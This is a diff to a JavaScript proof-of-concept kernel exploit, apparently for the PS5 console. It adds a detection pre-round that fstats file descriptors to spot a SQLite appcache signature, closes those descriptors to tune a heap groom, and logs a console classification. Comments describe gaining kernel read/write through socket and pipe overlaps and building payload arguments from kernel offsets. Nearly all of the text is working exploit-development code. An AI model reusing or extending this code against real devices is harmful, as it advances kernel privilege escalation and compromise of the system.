@@ -7,7 +7,8 @@
 // kprep creates pipe2+sockets, setsockopt options, uses kernel read/write via hitFd+36..43 to implement kernel_overlap_sockets and kernel_get_proc_file, then builds payload_args with getpid=libk+0x1ba50. Entry init should return payloadout=0 if full kernel RW/payload_init succeeds.
 // Experimental: +8 rounds of headroom for in-run tail fallback + cleanup.
 const P756_ROUNDS = 192;
-globalThis.POC_ROUNDS = P756_ROUNDS;
+// Smart-close adds a detection pre-round, so the groom needs one extra round.
+globalThis.POC_ROUNDS = P756_ROUNDS + (globalThis.CLOSE_APPCACHE !== false ? 1 : 0);
 globalThis.POC_QUIET = false;
 
 const P756_P = 0x600D00000;
@@ -683,24 +684,37 @@ function p756RecordLeaf(q, entry, level, addr, phys) {
 }
 
 function poc_run() {
-  const t = native_context.targets, R = globalThis.POC_ROUND;
+  const t = native_context.targets;
   const q = p756;
+  const SC = (globalThis.CLOSE_APPCACHE !== false);   // smart-close branch (default on)
+  const rawR = globalThis.POC_ROUND;
+  if (SC && rawR === 0) {
+    // Smart-close DETECTION pre-round: fstat the pristine baseline fds (before any of our
+    // own opens) so poc_done can confirm the SQLite appcache signature and close ONLY a
+    // verified-safe target. The groom then runs on R = rawR-1 (POC_ROUNDS is +1 for this).
+    const plan = [];
+    for (let fd = 0; fd <= 15; fd++) plan.push(p756S(189, [fd, q.statBuf + fd * 0x80], 'fst' + fd));
+    plan.push(p756E());
+    q.ridx = {}; plan.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
+    return plan;
+  }
+  const R = SC ? rawR - 1 : rawR;
   if (R === 0) {
-    const plan = [
-      p756S(5, [q.gcPath, 2], 'open_gc'),
-      p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'shm'),
-      p756S(482, [1, P756_SHMT, 0x180], 'xfer'),
-      p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'shm2'),
-      p756S(135, [1, 1, 0, q.sv], 'socketpair'),
-      p756S(5, [q.zeroPath, 0], 'open_zero'),
-      p756S(97, [17, 3, 0], 'rtm_socket'),
-      p756E(),
-    ];
-    // Console detector (read-only): fstat fds 0..23 into statBuf to fingerprint fd
-    // identity. The appcache/localStorage triple = regular files (one -shm = 32768B)
-    // among an otherwise char-device/socket baseline. Appended after errno; fstat
-    // never mutates fd state, so the groom is unaffected.
-    if (globalThis.CONSOLE_DETECT !== false) {
+    const plan = [];
+    // SMART CLOSE (before our opens): only the fstat-confirmed appcache fds (q.appcacheFds,
+    // set in the detection pre-round). On slim-transient this drops a 17-state to 14 so the
+    // realign grooms the better 14 path; on native-14/fat q.doClose is false => no close.
+    if (SC && q.doClose && q.appcacheFds) for (const fd of q.appcacheFds) plan.push(p756S(6, [fd], 'closeAC' + fd));
+    plan.push(p756S(5, [q.gcPath, 2], 'open_gc'));
+    plan.push(p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'shm'));
+    plan.push(p756S(482, [1, P756_SHMT, 0x180], 'xfer'));
+    plan.push(p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'shm2'));
+    plan.push(p756S(135, [1, 1, 0, q.sv], 'socketpair'));
+    plan.push(p756S(5, [q.zeroPath, 0], 'open_zero'));
+    plan.push(p756S(97, [17, 3, 0], 'rtm_socket'));
+    plan.push(p756E());
+    // Non-smart-close path keeps the post-open logging detector (SC path detects in the pre-round).
+    if (!SC && globalThis.CONSOLE_DETECT !== false) {
       for (let fd = 0; fd <= 15; fd++) plan.push(p756S(189, [fd, q.statBuf + fd * 0x80], 'fst' + fd));
     }
     q.ridx = {}; plan.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
@@ -1597,10 +1611,38 @@ function p756SetupExploit(q, c1, c2, tailChunks, expectedDups) {
 }
 
 function poc_done() {
-  const v = globalThis.POC_PREV, R = globalThis.POC_ROUND;
+  const v = globalThis.POC_PREV;
   const q = p756;
   const num = (x) => (x === null || x === undefined ? -2 : Number(BigInt.asIntN(64, x)));
   const rv = (tag) => num(v[q.ridx[tag]]);
+  const SC = (globalThis.CLOSE_APPCACHE !== false);
+  const rawR = globalThis.POC_ROUND;
+  if (SC && rawR === 0) {
+    // Detection pre-round: classify the fstat sweep, confirm the SQLite WAL appcache
+    // (a 32768B -shm among >=2 regular files) and pick the exact close set. Nothing is
+    // closed unless this safe signature is present, so native-14/fat consoles are untouched.
+    const T = { 0x8000: 'r', 0xc000: 's', 0x2000: 'c', 0x1000: 'p', 0x4000: 'd', 0x6000: 'b', 0xa000: 'l' };
+    let prof = '', reg = [], appFds = [], haveShm = false;
+    try {
+      const all = read_buffer(q.statBuf, 0x800);
+      for (let fd = 0; fd <= 15; fd++) {
+        const o = fd * 0x80, mode = all[o + 8] | (all[o + 9] << 8);
+        if (mode === 0) { prof += '.'; continue; }
+        const ifmt = mode & 0xf000; prof += (T[ifmt] || '?');
+        if (ifmt === 0x8000 && fd >= 4) {
+          let sz = 0; for (let i = 0; i < 6; i++) sz += all[o + 0x48 + i] * Math.pow(256, i);
+          reg.push(fd + ':' + sz); appFds.push(fd); if (sz === 32768) haveShm = true;
+        }
+      }
+    } catch (e) { prof = 'err'; }
+    q.doClose = (haveShm && appFds.length >= 2);
+    q.appcacheFds = q.doClose ? appFds : [];
+    // Debug detail only; the dashboard-facing CONSOLE_DETECT (with the final verdict) is
+    // emitted in the groom round once firstDup is known, so slim vs fat is distinguishable.
+    p756Sync('CONSOLE_PRE', `smartClose=${q.doClose ? 1 : 0}|close=${q.appcacheFds.join(',')}|reg=${reg.join(',')}|prof=${prof}`);
+    return false;
+  }
+  const R = SC ? rawR - 1 : rawR;
   if (R === 0) {
     q.gcFd = rv('open_gc'); q.shmFd = rv('shm'); q.xferFd = rv('xfer'); q.shm2Fd = rv('shm2'); q.zeroFd = rv('open_zero'); q.rtmFd = rv('rtm_socket');
     try {
@@ -1643,7 +1685,16 @@ function poc_done() {
     // files (one -shm = 32768B) among a char-device/socket baseline: present at fD=17 => removable
     // (slim-transient, close->14); absent => native fat. PS5 fstat(189) = freebsd11 stat:
     // st_mode@8 (uint16), st_size@0x48; S_IFMT 0xF000. (offsets per fd_paths.js, which found fd5/8/9.)
-    if (globalThis.CONSOLE_DETECT !== false && !q.consoleDetected) {
+    // Smart-close path already emitted CONSOLE_DETECT in the pre-round; here just confirm the
+    // post-close firstDup (should read 14 on a closed slim-transient). Non-SC path: full detect.
+    if (SC && !q.consoleDetected) {
+      q.consoleDetected = true;
+      const fdp = q.firstDup;
+      // doClose => we recovered a slim-transient 17 to 14; else classify by firstDup.
+      const verdict = q.doClose ? 'slim-transient' : (fdp === 14 ? 'slim' : fdp === 17 ? 'fat' : 'unknown');
+      p756Sync('CONSOLE_DETECT', `verdict=${verdict}|firstDup=${fdp}|closed=${q.doClose ? 1 : 0}|gc=${q.gcFd}`);
+    }
+    if (!SC && globalThis.CONSOLE_DETECT !== false && !q.consoleDetected) {
       q.consoleDetected = true;
       const fdp = q.firstDup, gc = q.gcFd, shm = q.shmFd, gap = (shm > gc + 1) ? 1 : 0;
       const T = { 0x1000: 'p', 0x2000: 'c', 0x4000: 'd', 0x6000: 'b', 0x8000: 'r', 0xa000: 'l', 0xc000: 's' };
